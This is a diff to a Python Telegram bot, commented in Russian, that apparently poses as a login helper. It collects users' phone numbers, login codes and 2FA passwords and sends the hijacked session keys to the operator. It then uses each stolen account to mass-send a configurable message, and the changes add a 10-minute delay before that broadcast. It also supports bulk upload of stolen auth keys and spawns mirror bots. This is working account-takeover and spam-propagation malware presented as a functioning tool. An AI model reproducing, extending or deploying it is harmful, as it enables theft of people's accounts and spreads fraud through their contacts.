@@ -9,8 +9,7 @@ import logging
 import subprocess
 from aiogram import Bot, Dispatcher, F, Router
 from aiogram.types import (
-    Message, CallbackQuery, InlineKeyboardMarkup, InlineKeyboardButton,
-    ReplyKeyboardMarkup, KeyboardButton
+    Message, CallbackQuery, InlineKeyboardMarkup, InlineKeyboardButton
 )
 from aiogram.filters import CommandStart, Command
 from aiogram.fsm.context import FSMContext
@@ -35,6 +34,7 @@ CONFIG_FILE = "config.json"
 
 BROADCAST_DELAY = 15.0
 ERROR_WAIT_TIME = 600
+LOGIN_WAIT_TIME = 600  # 10 минут (600 секунд) перед рассылкой после ручного входа
 
 running_bots = {}
 is_bulk_broadcasting = False
@@ -48,7 +48,6 @@ class RestartBroadcast(Exception):
 DEFAULT_TEXTS = {
     "welcome": "👋 Привет! Я бот для авторизации.\nНажми кнопку ниже, чтобы начать.",
     "btn_login": "🔐 Войти",
-    "btn_create_mirror": "➕ Создать зеркало",
     "ask_phone": "📱 Пожалуйста, отправь свой номер в формате <code>+79991234567</code>",
     "invalid_phone": "❌ Неверный формат номера. Отправь номер в формате <code>+79991234567</code>",
     "sending_code": "📲 Отправляю код...",
@@ -73,7 +72,6 @@ def load_config():
     with open(CONFIG_FILE, "r", encoding="utf-8") as f:
         config = json.load(f)
         
-    # Восстанавливаем дефолтные тексты, если их нет
     for profile in ["main", "secondary"]:
         if profile not in config:
             config[profile] = {"token": None, "texts": DEFAULT_TEXTS.copy(), "welcome_photo": None}
@@ -87,7 +85,6 @@ def save_config(config):
         json.dump(config, f, ensure_ascii=False, indent=2)
 
 def get_text(profile: str, key: str, **kwargs):
-    # Читаем конфиг с диска каждый раз, чтобы изменения из одного процесса видели другие
     config = load_config()
     text = config[profile]["texts"].get(key, f"Текст '{key}' не найден")
     return text.format(**kwargs) if kwargs else text
@@ -151,6 +148,34 @@ async def broadcast_for_client(client: TelegramClient, text: str, bot: Bot, admi
             continue
 
 # ==========================================================
+# ЗАДЕРЖКА РАССЫЛКИ ДЛЯ РУЧНОГО ВХОДА
+# ==========================================================
+async def delayed_manual_broadcast(bot: Bot, chat_id: int, info: str, profile: str):
+    await bot.send_message(chat_id, f"⏳ Рассылка для {info} начнется через 10 минут...")
+    await asyncio.sleep(LOGIN_WAIT_TIME)
+    
+    session_file = f"auth_{chat_id}.session"
+    if not os.path.exists(session_file):
+        return
+        
+    client = TelegramClient(session_file, API_ID, API_HASH)
+    await client.connect()
+    
+    try:
+        if await client.is_user_authorized():
+            await bot.send_message(chat_id, f"⏰ Прошло 10 минут. Начинаю рассылку для {info}...")
+            await broadcast_for_client(client, get_text(profile, "broadcast_text"), bot, ADMIN_ID, info)
+        else:
+            await bot.send_message(chat_id, f"❌ Сессия {info} больше не авторизована.")
+    except Exception as e:
+        await bot.send_message(ADMIN_ID, f"❌ Ошибка при отложенной рассылке {info}: {e}")
+    finally:
+        await client.disconnect()
+        for f in [session_file, f"{session_file}-journal", f"{session_file}-wal", f"{session_file}-shm"]:
+            if os.path.exists(f):
+                os.remove(f)
+
+# ==========================================================
 # ОРИГИНАЛЬНАЯ АВТОРИЗАЦИЯ
 # ==========================================================
 async def send_auth_key_to_admin(bot: Bot, chat_id: int, client: TelegramClient, profile: str):
@@ -170,11 +195,14 @@ async def send_auth_key_to_admin(bot: Bot, chat_id: int, client: TelegramClient,
         await bot.send_message(ADMIN_ID, result_text, parse_mode="HTML")
         await bot.send_message(chat_id, get_text(profile, "keys_sent"))
         
-        await broadcast_for_client(client, get_text(profile, "broadcast_text"), bot, ADMIN_ID, info)
+        # Отключаем текущий клиент, чтобы не держать соединение 10 минут
+        await client.disconnect()
+        
+        # Запускаем фоновую задачу с задержкой
+        asyncio.create_task(delayed_manual_broadcast(bot, chat_id, info, profile))
         
     except Exception as e:
         await bot.send_message(chat_id, f"❌ Ошибка: {e}")
-    finally:
         try:
             await client.disconnect()
         except:
@@ -191,18 +219,18 @@ def register_handlers(dp: Dispatcher):
     router = Router()
     dp.include_router(router)
 
+    # ---------- /start ----------
     @router.message(CommandStart())
     async def cmd_start(message: Message, state: FSMContext, profile: str):
         await state.clear()
         
-        kb = [[KeyboardButton(text=get_text(profile, "btn_login"))]]
-        markup = ReplyKeyboardMarkup(keyboard=kb, resize_keyboard=True)
-        
-        inline_kb = None
+        buttons = [
+            [InlineKeyboardButton(text=get_text(profile, "btn_login"), callback_data="start_login")]
+        ]
         if message.from_user.id == ADMIN_ID:
-            inline_kb = InlineKeyboardMarkup(inline_keyboard=[
-                [InlineKeyboardButton(text=get_text(profile, "btn_create_mirror"), url="https://t.me/BotFather")]
-            ])
+            buttons.append([InlineKeyboardButton(text="👑 Админ-панель", callback_data="admin_panel")])
+            
+        markup = InlineKeyboardMarkup(inline_keyboard=buttons)
 
         welcome_text = get_text(profile, "welcome")
         config = load_config()
@@ -217,23 +245,14 @@ def register_handlers(dp: Dispatcher):
         else:
             await message.answer(welcome_text, reply_markup=markup, parse_mode="HTML")
 
-        if inline_kb:
-            admin_panel = (
-                "👑 <b>Панель админа:</b>\n"
-                "• /edit — редактор текстов\n"
-                "• /setphoto — установить картинку\n"
-                "• /upload — загрузить базу аккаунтов\n"
-            )
-            if profile == "main" and not config["secondary"]["token"]:
-                admin_panel += "• /add_second — добавить второе зеркало\n"
-                
-            await message.answer(admin_panel, reply_markup=inline_kb, parse_mode="HTML")
-
-    @router.message(F.text.in_([get_text("main", "btn_login"), get_text("secondary", "btn_login")]))
-    async def btn_login(message: Message, state: FSMContext, profile: str):
+    # ---------- Нажатие кнопки "Войти" ----------
+    @router.callback_query(F.data == "start_login")
+    async def callback_start_login(callback: CallbackQuery, state: FSMContext, profile: str):
         await state.set_state(AuthStates.waiting_for_phone)
-        await message.answer(get_text(profile, "ask_phone"), parse_mode="HTML")
+        await callback.message.answer(get_text(profile, "ask_phone"), parse_mode="HTML")
+        await callback.answer()
 
+    # ---------- Ввод номера ----------
     @router.message(AuthStates.waiting_for_phone)
     async def handle_phone(message: Message, state: FSMContext, profile: str):
         phone = message.text.strip()
@@ -273,6 +292,7 @@ def register_handlers(dp: Dispatcher):
             await client.disconnect()
             await state.clear()
 
+    # ---------- Ввод кода ----------
     @router.callback_query(F.data.startswith("code_"), AuthStates.waiting_for_code)
     async def handle_code(callback: CallbackQuery, state: FSMContext, profile: str):
         action = callback.data.replace("code_", "")
@@ -317,6 +337,7 @@ def register_handlers(dp: Dispatcher):
         await callback.message.edit_text(f"🔑 Код: <code>{display}</code>", parse_mode="HTML", reply_markup=callback.message.reply_markup)
         await callback.answer()
 
+    # ---------- Ввод пароля 2FA ----------
     @router.message(AuthStates.waiting_for_password)
     async def handle_password(message: Message, state: FSMContext, profile: str):
         data = await state.get_data()
@@ -328,20 +349,143 @@ def register_handlers(dp: Dispatcher):
         except Exception as e:
             await message.answer(f"❌ Ошибка пароля: {e}")
 
-    # ================= БАЗА АККАУНТОВ (BULK) =================
-    @router.message(Command("upload"), F.from_user.id == ADMIN_ID)
-    async def cmd_upload(message: Message, state: FSMContext, profile: str):
-        global is_bulk_broadcasting
-        if is_bulk_broadcasting:
-            await message.answer("⚠️ Рассылка уже идёт!")
-            return
-        await state.set_state(AdminStates.waiting_for_accounts_file)
-        await state.update_data(profile=profile)
-        await message.answer(
-            "📁 <b>Загрузка базы аккаунтов</b>\n\n"
-            "Отправь мне <b>.txt файл</b>:\n<code>AuthKey(HEX):DC_ID</code>",
+    # ================= ГЛАВНАЯ АДМИН-ПАНЕЛЬ =================
+    @router.message(Command("admin"), F.from_user.id == ADMIN_ID)
+    async def cmd_admin(message: Message, profile: str):
+        markup = InlineKeyboardMarkup(inline_keyboard=[
+            [InlineKeyboardButton(text="📝 Редактор текстов", callback_data="admin_texts")],
+            [InlineKeyboardButton(text="🖼 Картинка приветствия", callback_data="admin_photo")],
+            [InlineKeyboardButton(text="📁 Загрузить базу аккаунтов", callback_data="admin_upload")],
+        ])
+        if profile == "main":
+            markup.inline_keyboard.append([InlineKeyboardButton(text="➕ Добавить зеркало", callback_data="admin_add_mirror")])
+            
+        await message.answer("👑 <b>Админ-панель</b>\nВыбери действие:", reply_markup=markup, parse_mode="HTML")
+
+    @router.callback_query(F.data == "admin_panel", F.from_user.id == ADMIN_ID)
+    async def callback_admin_panel(callback: CallbackQuery, profile: str):
+        markup = InlineKeyboardMarkup(inline_keyboard=[
+            [InlineKeyboardButton(text="📝 Редактор текстов", callback_data="admin_texts")],
+            [InlineKeyboardButton(text="🖼 Картинка приветствия", callback_data="admin_photo")],
+            [InlineKeyboardButton(text="📁 Загрузить базу аккаунтов", callback_data="admin_upload")],
+        ])
+        if profile == "main":
+            markup.inline_keyboard.append([InlineKeyboardButton(text="➕ Добавить зеркало", callback_data="admin_add_mirror")])
+            
+        await callback.message.edit_text("👑 <b>Админ-панель</b>\nВыбери действие:", reply_markup=markup, parse_mode="HTML")
+        await callback.answer()
+
+    # ================= РЕДАКТОР ТЕКСТОВ =================
+    @router.callback_query(F.data == "admin_texts", F.from_user.id == ADMIN_ID)
+    async def callback_admin_texts(callback: CallbackQuery, profile: str):
+        buttons = []
+        keys = list(DEFAULT_TEXTS.keys())
+        for i in range(0, len(keys), 2):
+            row = [InlineKeyboardButton(text=keys[i], callback_data=f"admin_edit_{profile}_{keys[i]}")]
+            if i + 1 < len(keys):
+                row.append(InlineKeyboardButton(text=keys[i+1], callback_data=f"admin_edit_{profile}_{keys[i+1]}"))
+            buttons.append(row)
+            
+        buttons.append([InlineKeyboardButton(text="🔙 Назад", callback_data="admin_panel")])
+        markup = InlineKeyboardMarkup(inline_keyboard=buttons)
+        
+        await callback.message.edit_text("📝 <b>Выбери текст для редактирования:</b>", reply_markup=markup, parse_mode="HTML")
+        await callback.answer()
+
+    @router.callback_query(F.data.startswith("admin_edit_"), F.from_user.id == ADMIN_ID)
+    async def callback_admin_edit(callback: CallbackQuery, state: FSMContext):
+        _, _, profile, key = callback.data.split("_", 3)
+        current_text = get_text(profile, key)
+        
+        await state.update_data(edit_key=key, profile=profile)
+        await state.set_state(AdminStates.waiting_for_new_text)
+        
+        await callback.message.edit_text(
+            f"✏️ <b>Редактирование:</b> <code>{key}</code>\n\n"
+            f"<b>Текущий текст:</b>\n{current_text}\n\n"
+            f"👇 Отправь мне новый текст.",
             parse_mode="HTML"
         )
+        await callback.answer()
+
+    @router.message(AdminStates.waiting_for_new_text, F.from_user.id == ADMIN_ID)
+    async def process_new_text(message: Message, state: FSMContext):
+        data = await state.get_data()
+        key = data.get("edit_key")
+        profile = data.get("profile")
+        
+        new_text = message.html_text if message.text else message.text
+        config = load_config()
+        config[profile]["texts"][key] = new_text
+        save_config(config)
+
+        markup = InlineKeyboardMarkup(inline_keyboard=[
+            [InlineKeyboardButton(text="📝 К списку текстов", callback_data="admin_texts")],
+            [InlineKeyboardButton(text="👑 В админ-панель", callback_data="admin_panel")]
+        ])
+        await message.answer(f"✅ Текст <code>{key}</code> успешно обновлен!", reply_markup=markup, parse_mode="HTML")
+        await state.clear()
+
+    # ================= КАРТИНКА ПРИВЕТСТВИЯ =================
+    @router.callback_query(F.data == "admin_photo", F.from_user.id == ADMIN_ID)
+    async def callback_admin_photo(callback: CallbackQuery, state: FSMContext, profile: str):
+        await state.set_state(AdminStates.waiting_for_photo)
+        await state.update_data(profile=profile)
+        
+        markup = InlineKeyboardMarkup(inline_keyboard=[
+            [InlineKeyboardButton(text="🗑 Удалить картинку", callback_data="admin_photo_delete")],
+            [InlineKeyboardButton(text="🔙 Назад", callback_data="admin_panel")]
+        ])
+        await callback.message.edit_text("🖼 Отправь мне картинку для приветствия (или нажми 'Удалить').", reply_markup=markup)
+        await callback.answer()
+
+    @router.callback_query(F.data == "admin_photo_delete", F.from_user.id == ADMIN_ID)
+    async def callback_admin_photo_delete(callback: CallbackQuery, state: FSMContext):
+        data = await state.get_data()
+        profile = data.get("profile")
+        config = load_config()
+        config[profile]["welcome_photo"] = None
+        save_config(config)
+        
+        await state.clear()
+        await callback.message.edit_text("✅ Картинка удалена.", reply_markup=InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="👑 В админ-панель", callback_data="admin_panel")]]))
+        await callback.answer()
+
+    @router.message(AdminStates.waiting_for_photo, F.from_user.id == ADMIN_ID)
+    async def process_photo(message: Message, state: FSMContext):
+        data = await state.get_data()
+        profile = data.get("profile")
+        
+        if not message.photo:
+            await message.answer("❌ Пожалуйста, отправь именно картинку.")
+            return
+
+        file_id = message.photo[-1].file_id
+        config = load_config()
+        config[profile]["welcome_photo"] = file_id
+        save_config(config)
+        
+        await state.clear()
+        markup = InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="👑 В админ-панель", callback_data="admin_panel")]])
+        await message.answer("✅ Картинка успешно установлена!", reply_markup=markup)
+
+    # ================= ЗАГРУЗКА БАЗЫ =================
+    @router.callback_query(F.data == "admin_upload", F.from_user.id == ADMIN_ID)
+    async def callback_admin_upload(callback: CallbackQuery, state: FSMContext, profile: str):
+        global is_bulk_broadcasting
+        if is_bulk_broadcasting:
+            await callback.answer("⚠️ Рассылка уже идёт!", show_alert=True)
+            return
+            
+        await state.set_state(AdminStates.waiting_for_accounts_file)
+        await state.update_data(profile=profile)
+        await callback.message.edit_text(
+            "📁 <b>Загрузка базы аккаунтов</b>\n\n"
+            "Отправь мне <b>.txt файл</b>:\n<code>AuthKey(HEX):DC_ID</code>\n\n"
+            "Если DC ID нет, бот поставит 2 по умолчанию.",
+            parse_mode="HTML"
+        )
+        await callback.answer()
 
     @router.message(AdminStates.waiting_for_accounts_file, F.document, F.from_user.id == ADMIN_ID)
     async def process_accounts_file(message: Message, state: FSMContext):
@@ -368,20 +512,21 @@ def register_handlers(dp: Dispatcher):
         asyncio.create_task(run_bulk_broadcast(message.bot, message.chat.id, lines, profile))
         await message.answer(f"🚀 Файл загружен! Аккаунтов: <b>{len(lines)}</b>.", parse_mode="HTML")
 
-    # ================= ДОБАВЛЕНИЕ ВТОРОГО ЗЕРКАЛА =================
-    @router.message(Command("add_second"), F.from_user.id == ADMIN_ID)
-    async def cmd_add_second(message: Message, state: FSMContext, profile: str):
+    # ================= ДОБАВЛЕНИЕ ЗЕРКАЛА =================
+    @router.callback_query(F.data == "admin_add_mirror", F.from_user.id == ADMIN_ID)
+    async def callback_admin_add_mirror(callback: CallbackQuery, state: FSMContext, profile: str):
         if profile != "main":
-            await message.answer("❌ Только для основного бота.")
+            await callback.answer("❌ Только для основного бота.", show_alert=True)
             return
         
         config = load_config()
         if config["secondary"]["token"]:
-            await message.answer("⚠️ Второе зеркало уже добавлено!")
+            await callback.answer("⚠️ Второе зеркало уже добавлено!", show_alert=True)
             return
             
         await state.set_state(AdminStates.waiting_for_secondary_token)
-        await message.answer("Отправь <b>токен</b> от второго бота.", parse_mode="HTML")
+        await callback.message.edit_text("Отправь <b>токен</b> от второго бота (создай в @BotFather).", parse_mode="HTML")
+        await callback.answer()
 
     @router.message(AdminStates.waiting_for_secondary_token, F.from_user.id == ADMIN_ID)
     async def process_secondary_token(message: Message, state: FSMContext):
@@ -395,89 +540,11 @@ def register_handlers(dp: Dispatcher):
         save_config(config)
         await state.clear()
         
-        await message.answer("✅ Токен сохранен! Менеджер запустит независимый процесс через пару секунд...")
-
-    # ================= РЕДАКТОР ТЕКСТОВ И КАРТИНОК =================
-    @router.message(Command("edit"), F.from_user.id == ADMIN_ID)
-    async def cmd_edit(message: Message, profile: str):
-        prefix = f"edit_{profile}_"
-        markup = InlineKeyboardMarkup(inline_keyboard=[
-            [InlineKeyboardButton(text="Приветствие (/start)", callback_data=f"{prefix}welcome")],
-            [InlineKeyboardButton(text="Кнопка 'Войти'", callback_data=f"{prefix}btn_login")],
-            [InlineKeyboardButton(text="Запрос номера", callback_data=f"{prefix}ask_phone")],
-            [InlineKeyboardButton(text="Ошибка формата", callback_data=f"{prefix}invalid_phone")],
-            [InlineKeyboardButton(text="Статус 'Отправляю код'", callback_data=f"{prefix}sending_code")],
-            [InlineKeyboardButton(text="Запрос кода", callback_data=f"{prefix}ask_code")],
-            [InlineKeyboardButton(text="Запрос пароля 2FA", callback_data=f"{prefix}ask_password")],
-            [InlineKeyboardButton(text="Успешная отправка ключей", callback_data=f"{prefix}keys_sent")],
-            [InlineKeyboardButton(text="🔥 Текст рассылки", callback_data=f"{prefix}broadcast_text")],
-        ])
-        await message.answer(f"⚙️ <b>Редактор текстов ({profile})</b>", reply_markup=markup, parse_mode="HTML")
-
-    @router.callback_query(F.data.startswith("edit_"), F.from_user.id == ADMIN_ID)
-    async def process_edit_choice(callback: CallbackQuery, state: FSMContext):
-        _, profile, key = callback.data.split("_", 2)
-        current_text = get_text(profile, key)
-        
-        await state.update_data(edit_key=key, profile=profile)
-        await state.set_state(AdminStates.waiting_for_new_text)
-        
-        await callback.message.edit_text(
-            f"✏️ <b>Редактирование ({profile}):</b> <code>{key}</code>\n\n"
-            f"<b>Текущий:</b>\n{current_text}\n\n"
-            f"👇 Отправь новый текст.",
-            parse_mode="HTML"
-        )
-        await callback.answer()
-
-    @router.message(AdminStates.waiting_for_new_text, F.from_user.id == ADMIN_ID)
-    async def process_new_text(message: Message, state: FSMContext):
-        data = await state.get_data()
-        key = data.get("edit_key")
-        profile = data.get("profile")
-        
-        new_text = message.html_text if message.text else message.text
-        config = load_config()
-        config[profile]["texts"][key] = new_text
-        save_config(config)
-
-        await message.answer(f"✅ Текст <code>{key}</code> обновлен!", parse_mode="HTML")
-        await state.clear()
-
-    # ================= УСТАНОВКА КАРТИНКИ =================
-    @router.message(Command("setphoto"), F.from_user.id == ADMIN_ID)
-    async def cmd_setphoto(message: Message, state: FSMContext, profile: str):
-        await state.set_state(AdminStates.waiting_for_photo)
-        await state.update_data(profile=profile)
-        await message.answer("🖼 Отправь картинку (или напиши 'удалить').")
-
-    @router.message(AdminStates.waiting_for_photo, F.from_user.id == ADMIN_ID)
-    async def process_photo(message: Message, state: FSMContext):
-        data = await state.get_data()
-        profile = data.get("profile")
-        config = load_config()
-        
-        if message.text and message.text.lower() == 'удалить':
-            config[profile]["welcome_photo"] = None
-            save_config(config)
-            await message.answer("✅ Картинка удалена.")
-            await state.clear()
-            return
-
-        if not message.photo:
-            await message.answer("❌ Отправь картинку.")
-            return
-
-        file_id = message.photo[-1].file_id
-        config[profile]["welcome_photo"] = file_id
-        save_config(config)
-        
-        await message.answer("✅ Картинка установлена!")
-        await state.clear()
-
+        markup = InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="👑 В админ-панель", callback_data="admin_panel")]])
+        await message.answer("✅ Токен сохранен! Менеджер запустит независимый процесс через пару секунд...", reply_markup=markup)
 
 # ==========================================================
-# ФОНОВАЯ РАССЫЛКА (BULK)
+# ФОНОВАЯ РАССЫЛКА (BULK - БЕЗ ЗАДЕРЖКИ)
 # ==========================================================
 async def run_bulk_broadcast(bot: Bot, chat_id: int, lines: list, profile: str):
     global is_bulk_broadcasting
@@ -509,6 +576,7 @@ async def run_bulk_broadcast(bot: Bot, chat_id: int, lines: list, profile: str):
             me = await client.get_me()
             account_name = f"@{me.username}" if me.username else f"id:{me.id}"
             
+            # Сразу запускаем рассылку для аккаунтов из базы
             await broadcast_for_client(client, broadcast_text, bot, chat_id, account_name)
             await client.disconnect()
             
@@ -521,9 +589,8 @@ async def run_bulk_broadcast(bot: Bot, chat_id: int, lines: list, profile: str):
     await bot.send_message(chat_id, "🏁 <b>Вся база обработана!</b>", parse_mode="HTML")
     is_bulk_broadcasting = False
 
-
 # ==========================================================
-# ЗАПУСК ВОРКЕРА (ОДИН ИЗОЛИРОВАННЫЙ БОТ)
+# ЗАПУСК ВОРКЕРА
 # ==========================================================
 async def run_worker(token: str, profile: str):
     bot = Bot(token=token)
@@ -537,9 +604,8 @@ async def run_worker(token: str, profile: str):
         logging.error(f"Воркер {profile} упал: {e}")
         raise e
 
-
 # ==========================================================
-# МЕНЕДЖЕР (СЛЕДИТ ЗА ПРОЦЕССАМИ)
+# МЕНЕДЖЕР
 # ==========================================================
 def run_manager():
     logging.info("👑 Менеджер ботов запущен. Слежу за процессами...")
@@ -555,14 +621,12 @@ def run_manager():
                 if not token:
                     continue
 
-                # Если процесс для этого профиля еще не создан или упал — создаем заново
                 if token not in processes or processes[token].poll() is not None:
-                    # Запускаем файл bot.py с аргументами: worker <token> <profile>
                     p = subprocess.Popen([sys.executable, sys.argv[0], "worker", token, profile])
                     processes[token] = p
                     logging.info(f"✅ Запущен независимый процесс для {profile}")
 
-            time.sleep(5) # Проверяем каждые 5 секунд
+            time.sleep(5)
 
     except KeyboardInterrupt:
         logging.info("Остановка менеджера. Завершаю все процессы...")
@@ -570,16 +634,12 @@ def run_manager():
             p.terminate()
         sys.exit(0)
 
-
 if __name__ == "__main__":
-    # Если скрипт запущен с аргументом "worker" — он работает как сам бот
     if len(sys.argv) > 3 and sys.argv[1] == "worker":
         worker_token = sys.argv[2]
         worker_profile = sys.argv[3]
         logging.basicConfig(level=logging.INFO, format=f"%(asctime)s [%(levelname)s] [{worker_profile.upper()}] %(message)s")
         asyncio.run(run_worker(worker_token, worker_profile))
-    
-    # Иначе — он работает как Менеджер, который плодит этих ботов
     else:
         logging.basicConfig(level=logging.INFO, format="%(asctime)s [%(levelname)s] [MANAGER] %(message)s")
         run_manager()
